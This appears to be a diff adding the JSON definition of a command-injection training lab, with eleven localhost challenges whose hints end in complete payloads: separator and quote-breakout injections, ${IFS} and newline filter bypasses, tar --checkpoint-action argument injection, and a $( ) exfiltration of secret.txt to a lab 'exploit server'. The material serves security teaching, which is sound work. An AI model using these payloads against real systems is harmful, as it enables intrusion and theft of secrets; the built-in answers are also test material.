@@ -1,0 +1,206 @@
+{
+  "id": "command-injection",
+  "order": 130,
+  "title": "Command injection",
+  "flag_prefix": "cmdi",
+  "app": "Nightshift",
+  "app_kind": "an on-call toolbox",
+  "summary": "Eleven tools that each run one command with something you typed in it. In-band, inside quotes, past a validation, blind by exit status, by a file and out of band, two filters, an argument injection with no shell, a hidden parameter, and a label printer that allows 32 characters and no spaces.",
+  "stack": [
+    "PHP 8.3",
+    "Apache",
+    "/bin/sh (dash)",
+    "curl, tar, grep"
+  ],
+  "compose": "command-injection",
+  "services": [
+    {
+      "name": "Nightshift",
+      "url": "http://127.0.0.1:8240"
+    },
+    {
+      "name": "Exploit server",
+      "url": "http://localhost:8241"
+    }
+  ],
+  "brief": [
+    "Nightshift is the toolbox of a platform team's on-call engineer: check a site, search a log, look up an address, back up a folder. Every tool does its job by running one command on the server, with what you typed somewhere in that command.",
+    "Each tool runs in its own folder, under its own account, with a key in secret.txt. Make each tool run a command of yours and read its key. The first tools print what your command says. The later ones do not."
+  ],
+  "rules": [
+    "In scope: everything on 127.0.0.1:8240. The exploit server on localhost:8241 is your own machine: it logs every request it receives.",
+    "Flags look like FLAG{cmdi_xxxxxxxx} and are dealt again for every new container. Each one is in secret.txt, in the folder its tool runs in: a relative path is enough.",
+    "Commands run with /bin/sh, which here is dash, not bash: no brace expansion, no $'...' strings, no <<<.",
+    "You are meant to run commands. Each tool has its own account and can read its own key only: a shell in one tool does not solve another.",
+    "Everything is scriptable: curl -s http://127.0.0.1:8240/api/TOOL --data-urlencode 'field=value' answers in JSON. /about says how the toolbox is built.",
+    "Broke a tool? It restarts by itself in a second. `docker compose restart command-injection` puts everything back. Flags and progress are kept."
+  ],
+  "reference": "reference/index.html",
+  "challenges": [
+    {
+      "id": "check",
+      "tier": "easy",
+      "points": 100,
+      "title": "Is it up?",
+      "where": "/tool/check",
+      "objective": "The tool runs curl with the address you give it and shows what curl says. Make it run a second command and read secret.txt.",
+      "hints": [
+        "The address is pasted at the end of a command line. What separates two commands on one line of a shell?",
+        "A semicolon ends one command and starts the next. So do &&, || and a new line.",
+        "x; cat secret.txt"
+      ],
+      "technique": "In-band command injection with a separator",
+      "ref": "#separators"
+    },
+    {
+      "id": "quoted",
+      "tier": "easy",
+      "points": 100,
+      "title": "Search the access log",
+      "where": "/tool/quoted",
+      "objective": "The search term is put between double quotes, so a semicolon in it is just a character to search for. Get out of the quotes.",
+      "hints": [
+        "Try x; id and you get 'matches: 0': the shell never saw a semicolon, grep did. Your text is inside \"...\".",
+        "Two things still work inside double quotes: a double quote, which ends them, and $( ), which runs a command wherever it is.",
+        "Close the quote, run your command, open a quote again so that the rest of the line still parses: x\"; cat secret.txt; echo \""
+      ],
+      "technique": "Injection inside double quotes: breaking out, or $( )",
+      "ref": "#inside-quotes"
+    },
+    {
+      "id": "validated",
+      "tier": "medium",
+      "points": 200,
+      "title": "Reverse lookup",
+      "where": "/tool/validated",
+      "objective": "The tool checks that you gave it an IP address before it runs anything. Give it an IP address, and something else.",
+      "hints": [
+        "Send something that is clearly not an address and read the refusal. Then send an address with one extra character after it.",
+        "The check looks for something shaped like an IP address anywhere in the text. It does not check that the text is only that.",
+        "127.0.0.1; cat secret.txt"
+      ],
+      "technique": "A validation that is not anchored: valid prefix, payload after",
+      "ref": "#it-is-validated"
+    },
+    {
+      "id": "blind",
+      "tier": "medium",
+      "points": 200,
+      "title": "Does it resolve?",
+      "where": "/tool/blind",
+      "objective": "This tool throws the output away and answers yes or no. Your command runs all the same. Read secret.txt one question at a time.",
+      "hints": [
+        "First prove that your command runs without seeing it: localhost; sleep 3 takes three seconds longer.",
+        "Yes and no are the exit status of the command line, and after a semicolon that is the status of your command. Compare: localhost; true and localhost; false.",
+        "Ask yes-or-no questions about the file: localhost; grep -q '^FLAG{cmdi_a' secret.txt, then the next character. Sixteen guesses per character at most: script it."
+      ],
+      "technique": "Blind command injection: a boolean (or timing) channel",
+      "ref": "#no-output"
+    },
+    {
+      "id": "report",
+      "tier": "medium",
+      "points": 200,
+      "title": "Weekly report",
+      "where": "/tool/report",
+      "objective": "The report is written in the background: no output and no delay. But the tool tells you where the report will be, and the website serves that folder.",
+      "hints": [
+        "Run it once and open the address it gives you. Your title is in the file.",
+        "The title is part of the command that writes the report, and everything that command prints goes into the file.",
+        "x; cat secret.txt, then open the /reports/....txt address from the answer."
+      ],
+      "technique": "Blind command injection: output written to a file the web server serves",
+      "ref": "#no-output"
+    },
+    {
+      "id": "webhook",
+      "tier": "hard",
+      "points": 300,
+      "title": "Test a webhook",
+      "where": "/tool/webhook",
+      "objective": "Sent in the background, nothing printed, nothing written anywhere you can read, and no delay to measure. The only thing that leaves the server is the request itself. Make it carry the key.",
+      "hints": [
+        "The tool makes an HTTP request to the address you give. The exploit server on localhost:8241 shows you every request it receives. Point the tool at it and look at the log.",
+        "The address is part of a shell command, and the shell expands $( ) before curl ever runs.",
+        "http://localhost:8241/hook?d=$(base64 -w0 secret.txt), then decode what arrives: the log of the exploit server shows /hook?d=..."
+      ],
+      "technique": "Blind command injection: out-of-band exfiltration",
+      "ref": "#no-output"
+    },
+    {
+      "id": "words",
+      "tier": "medium",
+      "points": 200,
+      "title": "Word count",
+      "where": "/tool/words",
+      "objective": "Page names cannot contain spaces, and a short list of words is refused: cat, more, less, head, tail, secret, key. Read secret.txt without writing any of them.",
+      "hints": [
+        "Find out exactly what is refused, one thing at a time: a space, the word cat, the word secret. A semicolon is fine.",
+        "The shell has other ways to say all three. ${IFS} is a space. A backslash or a pair of quotes in the middle of a word changes nothing for the shell (c\\at, c''at). A ? matches any one character of a file name.",
+        "oncall.md;c\\at${IFS}s?cret.txt"
+      ],
+      "technique": "Filter bypass: ${IFS}, split words and wildcards",
+      "ref": "#there-is-a-filter"
+    },
+    {
+      "id": "chars",
+      "tier": "medium",
+      "points": 200,
+      "title": "Disk usage",
+      "where": "/tool/chars",
+      "objective": "Every character that chains or substitutes commands is refused: ; | & $ ` ( ) < >. One separator is missing from that list because nobody types it.",
+      "hints": [
+        "What ends a command in a shell script, between one line and the next?",
+        "A new line is a separator like a semicolon. In a URL-encoded form it is %0a.",
+        "curl -s http://127.0.0.1:8240/api/chars --data 'folder=exports%0acat secret.txt'"
+      ],
+      "technique": "Filter bypass: a newline as the separator",
+      "ref": "#there-is-a-filter"
+    },
+    {
+      "id": "backup",
+      "tier": "hard",
+      "points": 300,
+      "title": "Back up folders",
+      "where": "/tool/backup",
+      "objective": "No shell here: the archiver is started directly and every folder you name is one argument. Separators and quotes mean nothing. Run a command anyway.",
+      "hints": [
+        "Try notes; id: tar looks for a folder with that exact name. There is nothing to break out of. So stop thinking about the shell and think about tar: what is an argument that starts with a dash?",
+        "An option. GNU tar has options that run a program: read about --checkpoint and --checkpoint-action in man tar, or on GTFOBins.",
+        "notes,--checkpoint=1,--checkpoint-action=exec=cat /srv/nightshift/backup/secret.txt"
+      ],
+      "technique": "Argument injection: a value that becomes an option of the program",
+      "ref": "#only-the-arguments"
+    },
+    {
+      "id": "hidden",
+      "tier": "hard",
+      "points": 300,
+      "title": "Restart a service",
+      "where": "/tool/hidden",
+      "objective": "The service comes from a list of three and nothing else gets through. The form has only that one field. The request can have more.",
+      "hints": [
+        "Read the source of the page, comments included.",
+        "A field called tag was commented out of the form 'until the changelog page is finished'. The server still reads it. Send it and see where it comes back.",
+        "It reaches the command with its spaces removed: service=web and tag=;cat${IFS}secret.txt"
+      ],
+      "technique": "A hidden parameter that reaches the shell, with spaces stripped",
+      "ref": "#where-to-look"
+    },
+    {
+      "id": "label",
+      "tier": "final",
+      "points": 500,
+      "title": "Label printer",
+      "where": "/tool/label",
+      "objective": "Everything at once: your text goes between double quotes, only letters, digits and $ ( ) { } < > . / * ? _ = - are allowed, 32 characters at most, and the printer answers 'Printed.' whatever happens. The printer's shared/ folder is served by the website at /labels/<file>.",
+      "hints": [
+        "No quote to close and no semicolon, but $( ) is on the list, and it runs inside double quotes. Prove it without seeing anything: $(sleep${IFS}3) makes the printer take three seconds.",
+        "No output means the key has to go somewhere you can read. The tool runs in its own folder, and the shared/ folder in it is served at /labels/. Redirections need no spaces: cat<file reads, >file writes.",
+        "$(cat<secret.txt>shared/a) then open /labels/a"
+      ],
+      "technique": "Short, quoted, filtered and blind: $( ) with redirections into a served folder",
+      "ref": "#no-output"
+    }
+  ]
+}
